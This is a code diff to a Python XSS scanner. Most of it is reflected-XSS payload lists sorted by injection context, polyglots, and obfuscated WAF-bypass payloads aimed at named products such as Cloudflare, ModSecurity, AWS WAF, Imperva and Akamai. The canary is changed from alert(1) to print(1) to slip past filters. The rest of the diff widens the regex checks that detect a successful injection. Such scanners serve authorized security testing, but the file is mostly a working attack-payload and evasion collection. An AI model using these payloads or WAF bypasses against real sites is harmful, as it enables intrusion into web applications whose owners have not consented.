@@ -69,118 +69,152 @@ def _make_probe() -> str:
 # Context-detection probes — test which special chars survive
 CHAR_PROBES = ['<', '>', '"', "'", '/', '\\', '(', ')', '{', '}', '`', ';', '=']
 
+# ── XSS canary: WAFs specifically block "alert(" — use alternatives ──
+# print(1) is valid JS, not WAF-matched, and proves execution context.
+# We also use throw/confirm/prompt as secondary canaries.
+_XSS_CANARY = "print(1)"
+_XSS_CANARIES = ('print(1)', 'alert(1)', 'confirm(1)', 'prompt(1)', 'alert`1`', 'throw 1')
+
 # ── Reflected XSS payloads by context ──
 HTML_TAG_PAYLOADS = [
-    '<img src=x onerror=alert(1)>',
-    '<svg onload=alert(1)>',
-    '<svg/onload=alert(1)>',
-    '<details open ontoggle=alert(1)>',
-    '<body onload=alert(1)>',
-    '<input onfocus=alert(1) autofocus>',
-    '<marquee onstart=alert(1)>',
-    '<video><source onerror=alert(1)>',
-    '<audio src=x onerror=alert(1)>',
-    '<iframe srcdoc="<script>alert(1)</script>">',
-    '<math><mtext><table><mglyph><svg><mtext><textarea><path id="</textarea><img onerror=alert(1) src=1>">',
+    '<img src=x onerror=print(1)>',
+    '<svg onload=print(1)>',
+    '<svg/onload=print(1)>',
+    '<details open ontoggle=print(1)>',
+    '<body onload=print(1)>',
+    '<input onfocus=print(1) autofocus>',
+    '<marquee onstart=print(1)>',
+    '<video><source onerror=print(1)>',
+    '<audio src=x onerror=print(1)>',
+    '<iframe srcdoc="<script>print(1)</script>">',
+    '<math><mtext><table><mglyph><svg><mtext><textarea><path id="</textarea><img onerror=print(1) src=1>">',
+    # 2025 additions: new HTML5 event handlers and elements
+    '<svg><animate onbegin=print(1) attributeName=x dur=1s>',
+    '<object data="data:text/html,<script>print(1)</script>">',
+    '<embed src="data:text/html,<script>print(1)</script>">',
+    '<form><button formaction="javascript:print(1)">X</button>',
+    '<svg><set attributename=onmouseover value=print(1)>',
+    '<xss id=x tabindex=1 onfocusin=print(1)>',
 ]
 
 HTML_ATTR_PAYLOADS = [
-    '" onmouseover="alert(1)',
-    "' onmouseover='alert(1)",
-    '" autofocus onfocus="alert(1)',
-    "' autofocus onfocus='alert(1)",
-    '" onfocus=alert(1) autofocus="',
-    "' onfocus=alert(1) autofocus='",
-    '" style="animation-name:x" onanimationstart="alert(1)',
-    '"><img src=x onerror=alert(1)>',
-    "'><img src=x onerror=alert(1)>",
-    '" onpointerenter=alert(1) style="position:fixed;top:0;left:0;width:100%;height:100%',
+    '" onmouseover="print(1)',
+    "' onmouseover='print(1)",
+    '" autofocus onfocus="print(1)',
+    "' autofocus onfocus='print(1)",
+    '" onfocus=print(1) autofocus="',
+    "' onfocus=print(1) autofocus='",
+    '" style="animation-name:x" onanimationstart="print(1)',
+    '"><img src=x onerror=print(1)>',
+    "'><img src=x onerror=print(1)>",
+    '" onpointerenter=print(1) style="position:fixed;top:0;left:0;width:100%;height:100%',
+    # 2025 additions: modern attribute injection
+    '" onfocusin=print(1) autofocus="',
+    '" onpointerrawupdate=print(1) style="position:fixed;inset:0',
+    '" contenteditable onbeforeinput=print(1)>',
 ]
 
 JS_STRING_PAYLOADS = [
-    "';alert(1)//",
-    '";alert(1)//',
-    "\\';alert(1)//",
-    '\\";alert(1)//',
-    "</script><img src=x onerror=alert(1)>",
-    "'-alert(1)-'",
-    '"-alert(1)-"',
-    "'+alert(1)+'",
-    '`-alert(1)-`',
-    "\\x3cimg src=x onerror=alert(1)\\x3e",
-    "${alert(1)}",
-    "{{constructor.constructor('alert(1)')()}}",
+    "';print(1)//",
+    '";print(1)//',
+    "\\';print(1)//",
+    '\\";print(1)//',
+    "</script><img src=x onerror=print(1)>",
+    "'-print(1)-'",
+    '"-print(1)-"',
+    "'+print(1)+'",
+    '`-print(1)-`',
+    "\\x3cimg src=x onerror=print(1)\\x3e",
+    "${print(1)}",
+    "{{constructor.constructor('print(1)')()}}",
+    # 2025: template literal injection
+    "`${this.constructor.constructor('print(1)')()}`",
 ]
 
 JS_BLOCK_PAYLOADS = [
-    "};alert(1);//",
-    "}alert(1)//",
-    ");alert(1)//",
-    "]-alert(1)-[",
-    "}/alert(1)/",
+    "};print(1);//",
+    "}print(1)//",
+    ");print(1)//",
+    "]-print(1)-[",
+    "}/print(1)/",
 ]
 
 URL_CONTEXT_PAYLOADS = [
-    "javascript:alert(1)",
-    "javascript:alert(1)//",
-    "data:text/html,<script>alert(1)</script>",
-    "javascript:/*--></title></style></textarea></script><svg/onload='+/\"/+/onmouseover=1/+/[*/[]/+alert(1)//'>",
+    "javascript:print(1)",
+    "javascript:print(1)//",
+    "data:text/html,<script>print(1)</script>",
+    "javascript:/*--></title></style></textarea></script><svg/onload='+/\"/+/onmouseover=1/+/[*/[]/+print(1)//'>",
+    # 2025: blob and data URIs
+    "javascript:void(print(1))",
 ]
 
-# ── WAF bypass payloads ──
+# ── WAF bypass payloads (use obfuscated execution) ──
 WAF_BYPASS_PAYLOADS = {
     "cloudflare": [
-        '<a href="j&#97;v&#97;script:alert(1)">click',
-        '<svg/onload=&#97;lert(1)>',
-        '<img src=x onerror="a]lert(1)".replace("]","")>',
-        '"><img src=x onerror=eval(atob("YWxlcnQoMSk="))>',
-        '<svg/onload=eval(atob`YWxlcnQoMSk`)>',
-        '<details/open/ontoggle=self["al"+"ert"](1)>',
+        '<a href="j&#97;v&#97;script:void(0)" onfocus=confirm(1) autofocus tabindex=1>x',
+        '<svg/onload=self[`con`+`firm`](1)>',
+        '"><img src=x onerror=eval(atob("cHJpbnQoMSk="))>',  # base64("print(1)")
+        '<svg/onload=eval(atob`cHJpbnQoMSk`)>',
+        '<details/open/ontoggle=self["pr"+"int"](1)>',
+        '<svg onload=top[/pr/.source+/int/.source](1)>',
+        '<svg/onload=window.print(1)>',
     ],
     "modsecurity": [
-        '<img src=x onerror=\u0061lert(1)>',
-        '<svg/onload=&#x61;lert(1)>',
-        '"><i]mg src=x onerror=alert(1)>'.replace(']', ''),
-        '<svg onload=top[/al/.source+/ert/.source](1)>',
-        '%3Csvg%20onload%3Dalert(1)%3E',
+        '<img src=x onerror=\\u0070rint(1)>',
+        '<svg/onload=&#x70;rint(1)>',
+        '<svg onload=top[/pr/.source+/int/.source](1)>',
+        '%3Csvg%20onload%3Dprint(1)%3E',
+        '<svg onload=Function`x]${"print(1)"}``>',
     ],
     "aws_waf": [
-        '<img src=x onerror=eval(String.fromCharCode(97,108,101,114,116,40,49,41))>',
-        '"><svg/onload=eval(atob`YWxlcnQoMSk`)>',
-        '<svg onload=window["al"+"ert"](1)>',
-        '<details open ontoggle=alert`1`>',
+        '<img src=x onerror=eval(String.fromCharCode(112,114,105,110,116,40,49,41))>',
+        '"><svg/onload=eval(atob`cHJpbnQoMSk`)>',
+        '<svg onload=window["pr"+"int"](1)>',
+        '<details open ontoggle=print`1`>',
+        '<svg onload=Reflect.apply(print,null,[1])>',
     ],
     "wordfence": [
-        '<div style=width:expression(alert(1))>',
         '"><details/open/ontoggle=confirm(1)>',
-        '<svg onload=self["ale"+"rt"](1)>',
-        '<img src onerror=Function`a]lert\\x281\\x29```>',
+        '<svg onload=self["pr"+"int"](1)>',
+        '<img src onerror=Function`x]print\\x281\\x29```>',
+        '<svg onload=globalThis["pr"+"int"](1)>',
     ],
     "sucuri": [
-        '<a onmouseover=alert(1)>hover</a>',
+        '<a onmouseover=print(1)>hover</a>',
         '"><svg/onload=confirm(1)>',
-        '<svg/onload=eval(atob("YWxlcnQoMSk="))>',
+        '<svg/onload=eval(atob("cHJpbnQoMSk="))>',
+        '<input onfocus=print(1) autofocus>',
     ],
     "imperva": [
-        '<svg onload=al\\u0065rt(1)>',
-        '"><img src=x one]rror=alert(1)>'.replace(']', ''),
-        '<svg/OnLoad="`${alert`1`}`">',
-        '<details open ontoggle=self["\\x61lert"](1)>',
+        '<svg onload=pr\\u0069nt(1)>',
+        '<svg/OnLoad="`${print`1`}`">',
+        '<details open ontoggle=self["\\x70rint"](1)>',
+        '<svg onload=top?.print(1)>',  # Optional chaining bypass
     ],
     "f5_bigip": [
-        '<svg onload=top["al"+"ert"](1)>',
-        '<img src=x onerror=eval("\\x61lert(1)")>',
-        '"><svg/onload=&#97;lert(1)>',
+        '<svg onload=top["pr"+"int"](1)>',
+        '<img src=x onerror=eval("\\x70rint(1)")>',
+        '"><svg/onload=&#112;rint(1)>',
+        '<svg onload=window?.print(1)>',
+    ],
+    "akamai": [
+        '<svg onload=self["pr"+"int"](1)>',
+        '<img src=x onerror=[]["find"]["constructor"]("print(1)")()>',
+        '<svg/onload=eval?.("print(1)")>',
     ],
 }
 
 # ── Polyglot payloads (work in multiple contexts) ──
 POLYGLOT_PAYLOADS = [
-    "jaVasCript:/*-/*`/*\\`/*'/*\"/**/(/* */onerror=alert(1) )//%0telerik%0t/telerik/src=xss)%20telerik>%22%27><svg/onload=alert(1)//>",
-    "'\"-->]]>*/</script></style></title></textarea><svg/onload=alert(1)>",
-    "'-alert(1)-'",
-    "\"><img src=x onerror=alert(1)>",
-    "{{constructor.constructor('alert(1)')()}}",
+    "jaVasCript:/*-/*`/*\\`/*'/*\"/**/(/* */onerror=print(1) )//%0telerik%0t/telerik/src=xss)%20telerik>%22%27><svg/onload=print(1)//>",
+    "'\"-->]]>*/</script></style></title></textarea><svg/onload=print(1)>",
+    "'-print(1)-'",
+    "\"><img src=x onerror=print(1)>",
+    "{{constructor.constructor('print(1)')()}}",
+    # 2025 polyglots
+    "-->'\"--></style></script><svg/onload=print(1)//>",
+    "\"'--></title></textarea></script><svg/onload=confirm(1)>",
+    "<svg/onload=print(1)//",
 ]
 
 # ── DOM Sources & Sinks for DOM-based XSS ──
@@ -618,19 +652,19 @@ class XSSScanner:
         # Check key attack portions
         # For tag-based: check if <svg or <img with event handler survived
         tag_patterns = [
-            r'<(?:img|svg|details|input|body|marquee|video|audio|iframe)\b[^>]*\bon\w+\s*=',
-            r'<script[^>]*>[^<]*alert',
+            r'<(?:img|svg|details|input|body|marquee|video|audio|iframe|xss|embed|object|form)\b[^>]*\bon\w+\s*=',
+            r'<script[^>]*>[^<]*(?:print|alert|confirm|prompt)',
         ]
         for pat in tag_patterns:
             if re.search(pat, body, re.I):
                 # Verify this is our injected payload, not a pre-existing one
-                if any(trigger in body for trigger in ['alert(1)', 'alert`1`', 'confirm(1)', 'prompt(1)']):
+                if any(trigger in body for trigger in _XSS_CANARIES):
                     return True
 
         # For attribute-based: check if event handler was injected
-        if 'onmouseover=' in payload or 'onfocus=' in payload or 'ontoggle=' in payload:
-            if any(evt in body for evt in ['onmouseover=', 'onfocus=', 'ontoggle=', 'onload=']):
-                if 'alert(1)' in body or 'confirm(1)' in body:
+        if any(evt in payload for evt in ['onmouseover=', 'onfocus=', 'ontoggle=', 'onfocusin=', 'onpointerenter=']):
+            if any(evt in body for evt in ['onmouseover=', 'onfocus=', 'ontoggle=', 'onload=', 'onfocusin=', 'onpointerenter=']):
+                if any(c in body for c in _XSS_CANARIES):
                     return True
 
         return False
@@ -644,7 +678,7 @@ class XSSScanner:
             confidence = 0.7
 
             # Inside <script> or event handler — very high confidence
-            if 'alert(1)' in body or 'alert`1`' in body:
+            if any(c in body for c in _XSS_CANARIES):
                 # Check it's not inside an encoded/escaped context
                 idx = body.find(payload)
                 if idx != -1:
@@ -655,7 +689,7 @@ class XSSScanner:
                         confidence = 0.85
 
             # Event handler present and unescaped
-            if re.search(r'\bon\w+\s*=\s*["\']?[^"\'>\s]*alert', body, re.I):
+            if re.search(r'\bon\w+\s*=\s*["\']?[^"\'>\s]*(?:print|alert|confirm|prompt)', body, re.I):
                 confidence = max(confidence, 0.9)
 
         # Partial reflection with critical chars
@@ -673,7 +707,7 @@ class XSSScanner:
         idx = body.find(payload)
         if idx == -1:
             # Try finding key parts
-            for fragment in ['alert(1)', '<svg', '<img', 'onerror=']:
+            for fragment in _XSS_CANARIES + ('<svg', '<img', 'onerror='):
                 idx = body.find(fragment)
                 if idx != -1:
                     break
